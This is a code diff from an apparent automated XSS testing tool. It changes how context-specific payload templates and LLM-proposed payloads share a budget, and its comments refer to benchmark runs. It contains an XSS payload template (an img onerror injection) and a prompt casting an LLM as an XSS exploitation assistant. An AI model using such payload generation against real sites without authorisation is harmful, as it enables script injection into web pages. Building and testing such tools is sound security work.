@@ -95,6 +95,23 @@ def _heuristic_payloads(context: str, marker_expr: str) -> list[str]:
     return table.get(context, [img, svg, f"<img src=x onerror='{marker_expr}'>"])
 
 
+def _context_templates(context: str, marker_expr: str) -> list[str]:
+    """The templates written for *this* context, or nothing when there is no such template.
+
+    The distinction matters for how the payload budget is shared. For a context with its own
+    entry the template is the observed side - the reflection was measured, and the template is
+    known to break out of what was measured - so it is worth taking slots from the model. For
+    ``html_text`` and ``unknown`` there is no such template: the fallthrough is a plain
+    ``<img>``/``<svg>`` pair that the probe's own default payload list already carries, so
+    prepending it would duplicate payloads and spend the model's slots on nothing. Measured:
+    doing that cost XBEN-050 its confirmation twice in a row while XBEN-048, whose context does
+    have a template, gained one.
+    """
+    specific = _heuristic_payloads(context, marker_expr)
+    generic = _heuristic_payloads("html_text", marker_expr)
+    return [] if specific == generic else specific
+
+
 def _llm_payloads(context: str, marker_expr: str, llm: Any, max_payloads: int) -> list[str]:
     system = (
         "You are an XSS exploitation assistant in an authorized security test. Given the "
@@ -139,7 +156,7 @@ def escalate_xss_payloads(
     unchanged, so this costs no additional page load; it changes which payloads fill the budget
     when both sources have something to offer.
     """
-    deterministic = _heuristic_payloads(context, marker_expr)
+    deterministic = _context_templates(context, marker_expr)
     proposed: list[str] = []
     if llm is not None:
         try:
@@ -147,8 +164,12 @@ def escalate_xss_payloads(
         except Exception:
             proposed = []
 
+    # With neither a context template nor a model proposal there would be nothing to try, and
+    # the contract is that this works with or without a model. The generic pair is the floor.
+    chosen = [*deterministic, *proposed] or _heuristic_payloads(context, marker_expr)
+
     deduped: list[str] = []
-    for payload in [*deterministic, *proposed]:
+    for payload in chosen:
         if payload and payload not in deduped:
             deduped.append(payload)
     return deduped[:max_payloads]
